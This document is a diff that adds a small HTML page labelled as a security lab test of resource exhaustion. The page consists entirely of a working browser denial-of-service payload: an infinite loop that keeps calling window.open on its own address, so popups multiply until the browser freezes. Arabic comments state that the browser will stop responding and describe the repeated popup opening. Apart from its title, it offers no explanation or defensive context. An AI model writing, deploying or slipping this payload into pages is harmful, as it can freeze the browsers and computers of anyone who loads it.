@@ -1,0 +1,17 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Security Lab Test</title>
+</head>
+<body>
+    <h1>Testing Resource Exhaustion...</h1>
+    <script>
+        // تحذير: هذا الكود سيجعل المتصفح يتوقف عن الاستجابة
+        while(true) {
+            console.log("Stressing CPU...");
+            // محاولة فتح نوافذ منبثقة بشكل متكرر
+            window.open(window.location.href); 
+        }
+    </script>
+</body>
+</html>
